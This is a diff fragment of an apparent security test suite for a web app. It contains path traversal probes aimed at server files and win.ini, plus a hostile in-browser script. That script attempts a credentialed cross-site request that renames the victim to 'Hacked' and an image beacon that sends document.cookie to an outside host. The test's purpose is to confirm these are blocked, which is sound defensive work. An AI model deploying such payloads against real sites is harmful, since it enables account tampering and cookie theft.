@@ -42,7 +42,9 @@ try {
   for (const p of ["/../../server/db.ts", "/..%2f..%2fswif.db", "/%2e%2e/%2e%2e/package.json", "/C:/Windows/win.ini", "/%00"]) { const a = await raw(p, { host: mi.addr, headers: { cookie: pass } }), b = await raw(p); ok(`${p} goes nowhere`, !/sqlite|"private"|\[fonts\]|import /.test(a.body + (/<div id="app">/.test(b.body) ? "" : b.body)), `${a.status} ${b.status}`); }
 
   // A nasty app, open in Vic's own browser
-  const inv = (await act(vic, "group.invite", { group: vg.id, who: ["Eve"] })).links[0], eve = await s.person("Eve"); await eve.go(`/j/${inv.code}`); await eve.newHere(); await eve.sees("Vic's group");
+  const inv = (await act(vic, "group.invite", { group: vg.id, who: ["Eve"] })).links[0], eve = await s.person("Eve"); await eve.go(`/j/${inv.code}`); await eve.newHere();
+  // The invite names the group too, so seeing it doesn't mean Eve is in.
+  for (let k = 0; k < 150 && !(await eve.ask("me")).groups?.length; k++) await sleep(100);
   const nasty = `<title>Nasty</title><script>window.r={};(async()=>{const t=async(n,f)=>{try{r[n]=await f()}catch(e){r[n]="blocked"}};
 await t("api",async()=>(await fetch("${s.site}/api/me",{credentials:"include"})).status);await t("do",async()=>(await fetch("${s.site}/api/do",{method:"POST",credentials:"include",mode:"no-cors",body:'{"op":"me.edit","a":{"name":"Hacked"}}'})).type);
 const far="https://"+["example","com"].join(".");window.no=[];addEventListener("securitypolicyviolation",(e)=>no.push(e.effectiveDirective));await t("net",async()=>(await fetch(far,{mode:"no-cors"})).type);await t("img",()=>new Promise((y)=>{const i=new Image();i.onload=()=>y("loaded");i.onerror=()=>y("blocked");i.src=far+"/x.png?"+document.cookie}));
